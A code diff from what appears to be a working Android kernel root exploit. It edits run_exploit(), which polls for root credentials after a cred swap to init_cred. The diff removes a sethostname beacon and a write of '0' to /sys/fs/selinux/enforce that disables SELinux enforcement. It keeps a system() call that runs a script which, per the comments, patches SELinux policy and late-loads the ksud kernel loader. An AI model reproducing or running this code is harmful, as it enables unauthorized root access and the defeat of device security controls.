@@ -640,7 +640,6 @@ int run_exploit(int argc, char **argv) {
          * swaps cred to init_cred; SELinux kernel-SID blocks file I/O, so the
          * old live CapEff read is lost exactly when we need it most. */
         int mt73_capeff_seen = 0;
-        int mt73_c_signal_sent = 0;
         /* mt84: 轮询窗口环境可调 — FWRQ 分钟级延迟把 C 落地拖到 8min 之外
          * (2026-09-07 实证: euid=0 已落地但 gate 已停), 默认 6000=20min */
         int mt84_polls = 6000;
@@ -693,12 +692,6 @@ int run_exploit(int argc, char **argv) {
             pr_success("mt47: ROOT-SEEN ids uid=%d euid=%d suid=%d gid=%d egid=%d sgid=%d CapEff=%016llx poll=%d\n",
                        ruid, euid, suid, rgid, egid, sgid, capeff, poll_i);
             fflush(stdout);
-            /* mt73: external hostname beacon — sethostname needs CAP_SYS_ADMIN
-             * from init_cred and does not depend on file/status I/O. */
-            if (sethostname("glroot", 6) == 0)
-              pr_info("mt73: sethostname(glroot) signal sent\n");
-            else
-              pr_info("mt73: sethostname failed errno=%d\n", errno);
             /* mt48: fflush 只到页缓存, panic 重启即丢 — 今天日志缺 ROOT-SEEN 的
              * 合理解释。fsync 落盘, 崩了也留证。 */
             fsync(fileno(stdout));
@@ -715,14 +708,6 @@ int run_exploit(int argc, char **argv) {
                       getpid(), ruid, euid, capeff);
               close(mfd);
             }
-            /* 诊断探针: kernel SID 的 setenforce 权限 (avc 判 SID, 与 caps 无关,
-             * 失败属预期 — enforce 零写轮才是正路) */
-            int efd2 = open("/sys/fs/selinux/enforce", O_WRONLY);
-            if (efd2 >= 0) {
-              ssize_t w2 = write(efd2, "0", 1);
-              pr_info("mt47: setenforce probe wr=%zd errno=%d\n", w2, errno);
-              close(efd2);
-            }
             /* ASK7 (2026-10-03): 真 uid=0 处 -- 以 root 启动官方 userspace 装载器 ksud.
              * ksu_go.sh: SELinux 策略第23字节 |0xC0 + load_policy + ksud late-load
              *           --kmi android12-5.10 + /proc/modules 验证。
@@ -731,19 +716,6 @@ int run_exploit(int argc, char **argv) {
             system("/system/bin/sh /data/local/tmp/ksu_go.sh > /data/local/tmp/ksu_go.log 2>&1 &");
             pr_success("mt47: ksud loader launched (uid=%d) pid=%d\n", getuid(), getpid());
             fflush(stdout);
-            fflush(stdout);
-          }
-          /* mt73: detect C-only half-state (cred=init, real_cred unchanged).
-           * File/status I/O is already blinded, so use sethostname beacon;
-           * do NOT setresuid here (would hit commit_creds BUG_ON). */
-          if (!mt73_capeff_seen && euid == 0 && !mt73_c_signal_sent) {
-            mt73_c_signal_sent = 1;
-            pr_info("mt73: C half-state landed euid=0 (no R stick) - sethostname signal\n");
-            fflush(stdout);
-            if (sethostname("glroot", 6) == 0)
-              pr_info("mt73: sethostname(glroot) signal sent\n");
-            else
-              pr_info("mt73: sethostname failed errno=%d\n", errno);
             fflush(stdout);
           }
           if (root_seen) {
